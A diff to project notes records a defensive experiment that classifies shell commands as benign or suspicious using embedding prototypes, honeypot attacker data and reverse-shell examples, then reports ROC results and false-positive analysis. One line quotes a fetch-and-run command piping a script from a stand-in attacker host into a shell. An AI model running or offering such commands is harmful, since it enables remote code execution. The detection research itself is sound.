@@ -117,6 +117,51 @@ No task trains anything.
 - **Learn:** How far does nearest-prototype classification get before real
   fine-tuning (Rung 1) is warranted?
 
+- **RESULT — measured 2026-07-07 (Experiment #2 + #2b, real data). BANKED.**
+  Real corpora (`experiments/02-command-anomaly/`, data gitignored, `get-data.sh`
+  refetches): **benign** = NL2Bash 10.6k dev one-liners; **honeypot** = 101 real
+  Cowrie SSH-attacker commands; **curated** = 46 published reverse-shells
+  (InternalAllTheThings); **hard-negatives** = 25 real installers/admin ops that
+  *look* scary but are benign (committed control). Method: a dozen example
+  commands/class → centroids → `margin = cos(susp) − cos(benign)`; threshold-free
+  ROC/PR-AUC + operating point at margin>0; rival = a fair keyword blocklist;
+  a **hard-negative gate** so a token-matcher can't win by matching scary words.
+  - **#2 — prototypes = reverse-shells only. Pre-registered FAIL, but diagnostic.**
+    Separation is *strong* (ROC-AUC **0.998** curated, **0.881** cross-distribution
+    honeypot) and at equal false-alarm budget it **beats the regex** on reverse-shell
+    variants (**90% vs 55%** recall @1.4% FP — catches keyword-free payloads a regex
+    misses). BUT at its natural threshold it flags **11% of benign**, loses F1 to the
+    blocklist, and flags **92% of legit installers** (worse than the regex).
+  - **#2b — the cheap fix FIRST (Exp-#1 discipline).** Add 6 real dropper examples to
+    the suspicious prototypes (still zero-training). Honeypot recall @equal-FP jumps
+    **7% → 48%** ⇒ **the cross-family miss was LABELS, not a training need — the
+    pre-registered "wants Rung-1" was wrong.** But hard-negative flags move **92% → 96%**
+    (unmoved) ⇒ installer-vs-dropper is an **input ceiling**: `curl sh.rustup.rs | sh`
+    and `curl evil/x.sh | sh` are the *same command*; the deciding info (URL reputation)
+    isn't in the text, so no labels and no fine-tune on command-text can fix it.
+  - **FP decomposition (`analyze-fp.js`) — where the over-reporting really comes from.**
+    Of the 11% benign false positives, only **21% reach a remote endpoint** (a "URL-LLM"
+    could adjudicate); the other **79% have no network excuse — an 8.7%-of-benign residual
+    a URL stage can't touch.** 90% of that residual is **pure vocabulary noise**
+    (`alias foo="printf"`, `file /bin/bash`, `mktemp -d`, `python -m json.tool`) flagged
+    only because it shares tokens (`bash`/`sh`/`python`/`eval`/backticks/`.sh`) with the
+    malicious examples. The frozen embedder conflates *"mentions a shell"* with *"is an attack."*
+  - **Verdict: router-not-blocker.** Per-command intent is underdetermined, so this can't
+    safely *block*; its honest home is a **recall-first escalation signal** (catch novel
+    payloads a regex misses, escalate the ambiguous ones). The problem relocated three times:
+    (#2) looks like a fine-tune need → (#2b) no, that was labels; the trap is *input* →
+    (FP-decomp) the *bulk* of the noise is neither — it's *representation*.
+
+- **DO NOT REPEAT — settled (so a future session doesn't burn time):**
+  - ❌ **Don't reach for a Rung-1 fine-tune to fix cross-family generalization** — #2b showed
+    broader *labels* (still Rung 0) fix that cheaply. That is NOT the reason to fine-tune.
+  - ❌ **Don't bank on a downstream "URL-LLM" to fix the false-positive spam** — measured, it
+    addresses only ~21% of the false alarms; 79% (8.7% of benign) has no URL to check.
+  - ✅ **The one genuinely-motivated Rung-1 case here is REPRESENTATION:** teach the model that
+    shell-vocabulary ≠ malicious intent, to kill the ~8.7% vocabulary-driven benign FPs. Neither
+    better labels nor a URL stage can. Revisit only if command-anomaly becomes the chosen wedge.
+  - Repro: `experiments/02-command-anomaly/{get-data.sh, run.js, run-2b.js, analyze-fp.js}`.
+
 ### 4.3 The router
 - **What:** Triage a request: **handle locally (cheap) vs escalate to a frontier
   API (expensive)**.
@@ -170,7 +215,9 @@ This is a learning exercise; "done" means each POC answers its question:
 - [x] **Log anomaly: DONE (2026-07-06).** Rules win on structured logs; model's
       only niche is messy free-text, where it's *calm but not yet proven to catch*.
       Rules-first verdict banked. (See §4.1 RESULT.)
-- [ ] Command anomaly: sensible benign/suspicious split with a dozen examples.
+- [x] **Command anomaly: DONE (2026-07-07).** Strong separation, but per-command
+      intent is underdetermined → **router-not-blocker**. Cross-family miss was
+      *labels* (cheap), not training; the residual spam is *representation*. (See §4.2 RESULT.)
 - [ ] Router: clean local/cloud triage on held-out queries.
 - [ ] Entity resolution: same/different pairs separate above a stable threshold.
 - [ ] Overall: a defensible feel for **where Rung 0 is enough vs where Rung 1
@@ -178,8 +225,11 @@ This is a learning exercise; "done" means each POC answers its question:
 
 ## 8. Open questions / next
 
-- Which POC most *wants* to graduate to Rung 1? (Command anomaly is the likely
-  candidate — "suspicious" is subtle and label-driven.)
+- ~~Which POC most *wants* to graduate to Rung 1? (Command anomaly is the likely
+  candidate — "suspicious" is subtle and label-driven.)~~ **ANSWERED (§4.2):** command
+  anomaly's Rung-1 case is **representation** (shell-vocabulary ≠ malicious), NOT labels
+  (those are a cheap Rung-0 fix) and NOT the URL trap (an input problem). Only worth the
+  fine-tune if command-anomaly becomes the wedge.
 - ~~Log anomaly: templating before embeddings — does the cheap layer cover most
   of the value?~~ **ANSWERED (§4.1):** yes on structured logs (rule beats model);
   the cheap layer is enough there. Model only earns its place on messy free-text.
